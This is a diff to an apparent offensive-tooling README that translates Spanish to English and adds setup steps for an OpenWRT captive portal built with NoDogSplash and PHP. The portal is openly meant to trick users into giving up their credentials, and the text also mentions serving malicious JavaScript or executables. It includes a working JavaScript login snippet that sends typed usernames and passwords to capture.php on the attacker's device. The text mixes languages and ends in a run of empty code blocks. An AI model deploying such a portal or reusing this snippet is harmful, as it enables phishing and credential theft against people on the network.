@@ -366,20 +366,91 @@ We can see the deciphered traffic, and therefore, the credentials in clear text.
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/test1.png)
 
 
-# Portal capacitativo para OpenWRT
+# Capacitive portal for OpenWRT
 Install NoDogSplash through the web interface or from Github
 
-Install PHP
+### Install PHP
 Since the NoDogSplash server is not compatible with PHP, this allows me to use PHP with the default OpenWRT uHTTPd server without installing another independent web server. Installing PHP is easy through SSH with the command
 
 ```console
 opkg install php5 php5-cgi.
 ```
 If this does not work, make sure you have the line `src/gz barrier_breaker_oldpackages http://downloads.openwrt.org/barrier_breaker/14.07/ar71xx/generic/packages/oldpackages/` in your `/etc/opkg.config` file and update the list of packages.
-En `/etc/config/uhttpd`, agrega el intérprete de la lista de líneas `.php = /usr/bin/php-cgi` a la sección _principal_.
 
-Configurar la página de bienvenida y capturar las credenciales
-Queremos crear una página de presentación específica para nuestro entorno objetivo en un intento de engañar a los usuarios para que nos envíen sus credenciales. También podríamos intentar ejecutar JavaScript malicioso o servir un archivo malicioso como un archivo ejecutable, una extensión del navegador o PDF.
+In `/etc/config/uhttpd`, add the interpreter of the line list `.php = /usr/bin/php-cgi` to the 'main' section.
+
+### Set up the welcome page and capture the credentials
+We want to create a specific presentation page for our target environment in an attempt to trick users into sending their credentials. We could also try to run malicious JavaScript or serve a malicious file such as an executable file, a browser extension or PDF.
+
+Para capturar las credenciales enviadas, utilizo el siguiente código para el formulario de inicio de sesión (snippet):
+`
+<script type="text/javascript">
+ function submitTextToCapture() {
+      username = document.getElementById("username").value;
+      password = document.getElementById("password").value;
+      window.location = "http://192.168.0.1/capture.php?username=" + username + "&password=" + password;
+    }
+</script>
+<form class="login-form">
+ <input type="text" id="username" placeholder="username"/>
+ <input type="password" id ="password" placeholder="password"/>
+ <button type="button" id="button" onclick="submitTextToCapture()">Continue</button>
+</form>
+
+`
+
+```console
+
+```
+
+```console
+
+```
+
+```console
+
+```
+
+```console
+
+```
+
+```console
+
+```
+
+```console
+
+```
+
+```console
+
+```
+
+```console
+
+```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
